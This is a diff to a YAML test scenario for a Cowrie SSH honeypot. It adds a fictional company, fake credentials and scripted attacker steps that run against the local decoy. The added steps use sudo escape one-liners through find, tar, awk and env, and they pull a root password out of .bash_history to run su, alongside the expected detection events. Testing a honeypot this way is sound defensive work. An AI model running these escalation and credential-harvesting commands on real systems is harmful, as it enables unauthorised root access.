@@ -4,7 +4,11 @@ parametros:
   nombreEquipo: srv-prueba
   puertoSsh: 22299
   sistema: debian-12
-  accesos: "root:x:!root\nroot:x:*"
+  accesos: "root:x:!root\nroot:x:*\nubuntu:x:*"
+# La empresa común a las trampas del sensor, como la mandaría la consola en
+# ${sd.mundo}: el usuario del sistema es quien la administra y /etc/hosts nombra
+# sus equipos (el último ataque lo comprueba).
+mundo: 'd=acme.es;e=Acme;p=jgarcia/Juan Garcia,mlopez/Marta Lopez;h=db/acme-db03/192.0.2.10/3306/webapp/SolMar1234!,bak/acme-bak05/192.0.2.10/9443/backup/Faro5555#;a=jgarcia/Pino4321@'
 ataques:
   # Contraseña rechazada (root:x:!root) y después una que entra y teclea un comando.
   # Se repite hasta que Cowrie contesta (con la máquina cargada tarda en arrancar):
@@ -102,6 +106,47 @@ ataques:
       - sh
       - -c
       - "head -c 1048576 /dev/urandom > /tmp/carga.bin && for i in 1 2 3; do sshpass -p 'Prueba-2026' scp -O -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -P ${puertoSsh} /tmp/carga.bin root@127.0.0.1:/tmp/carga.bin && exit 0; sleep 2; done; exit 1"
+  # Dejar actuar (de serie): entra como un usuario normal, mira sudo -l, usa el
+  # escape del binario que salga (depende de la semilla) y luego hace su - con
+  # la clave de root que deja ver el .bash_history. No puede fallar: si no da
+  # root, la subida de privilegios fingida está rota.
+  - imagen: atacante
+    puedeFallar: false
+    orden:
+      - sh
+      - -c
+      - |
+        entrar() { sshpass -p 'Prueba-2026' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} ubuntu@127.0.0.1 "$1"; }
+        b=$(entrar 'sudo -l' | tr -d '\r' | grep -o 'NOPASSWD: /usr/bin/[a-z]*' | sed 's,.*/,,')
+        case "$b" in
+          find) o='sudo find . -maxdepth 0 -exec /bin/sh -c id \;' ;;
+          tar) o='sudo tar -cf /dev/null /dev/null --checkpoint=1 "--checkpoint-action=exec=sh -c id"' ;;
+          awk) o="sudo awk 'BEGIN {system(\"id\")}'" ;;
+          env) o='sudo env /bin/sh -c id' ;;
+          *) echo "sudo -l no enseña la regla: [$b]"; exit 1 ;;
+        esac
+        entrar "$o" | grep -q 'uid=0(root)' || { echo "el escape de $b no da root"; exit 1; }
+        clave=""
+        for u in $(entrar 'ls /home' | tr -d '\r'); do
+          c=$(entrar "cat /home/$u/.bash_history" | tr -d '\r' | grep 'mysql -u root' | grep -o "p'[^']*'" | head -1 | sed "s/^p'//; s/'$//")
+          [ -n "$c" ] && clave="$c"
+        done
+        test -n "$clave" || { echo 'el historial no deja ver la clave'; exit 1; }
+        (sleep 2; printf 'su -\n'; sleep 1; printf '%s\n' "$clave"; sleep 1; printf 'id\n'; sleep 1; printf 'exit\n'; sleep 1; printf 'exit\n'; sleep 1) | sshpass -p 'Prueba-2026' ssh -tt -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} ubuntu@127.0.0.1 > /tmp/su.txt 2>&1 || true
+        grep -q 'uid=0(root)' /tmp/su.txt || { echo 'su con la clave del historial no da root'; cat /tmp/su.txt; exit 1; }
+  # Un mismo mundo: el usuario del sistema y /etc/hosts salen de él.
+  - imagen: atacante
+    puedeFallar: false
+    orden:
+      - sh
+      - -c
+      - |
+        entrar() { sshpass -p 'Prueba-2026' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} root@127.0.0.1 "$1"; }
+        entrar 'ls /home' | grep -q jgarcia || { echo 'el usuario no es el del mundo'; exit 1; }
+        entrar 'cat /etc/hosts' | grep -q 'acme-db03.acme.es' || { echo '/etc/hosts no sale del mundo'; exit 1; }
+        entrar 'cat /home/jgarcia/.bash_history' | grep -q 'acme-db03.acme.es' || { echo 'el historial no salta al mundo'; exit 1; }
+        # El acceso del mundo (el que la web deja ver en su script de despliegue) abre el SSH.
+        sshpass -p 'Pino4321@' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} jgarcia@127.0.0.1 id | grep -q 'uid=1000(jgarcia)' || { echo 'el acceso del mundo no abre el SSH'; exit 1; }
 espera:
   - { accion: conexion, conexion: true }
   - { accion: autenticacion, detalle: { password: root, eventid: cowrie.login.failed } }
@@ -138,3 +183,21 @@ espera:
   - { detalle: { eventid: cowrie.session.closed, ritmo: pasted } }
   # La subida por scp, con su hash.
   - { accion: escritura, detalle: { eventid: cowrie.session.file_upload } }
+  # Dejar actuar: la subida de privilegios fingida, paso a paso.
+  - { accion: comando, detalle: { eventid: cowrie.sugardaddy.escalada, tecnica: sudo-list } }
+  - {
+      accion: comando,
+      severidad: critica,
+      detalle: { eventid: cowrie.sugardaddy.escalada, tecnica: sudo-gtfobins, resultado: root }
+    }
+  - {
+      accion: comando,
+      severidad: critica,
+      detalle: { eventid: cowrie.sugardaddy.escalada, tecnica: su-password, resultado: root }
+    }
+  # El acceso del mundo abre el SSH como quien administra la empresa.
+  - {
+      accion: autenticacion,
+      usuario: jgarcia,
+      detalle: { eventid: cowrie.login.success, password: Pino4321@ }
+    }
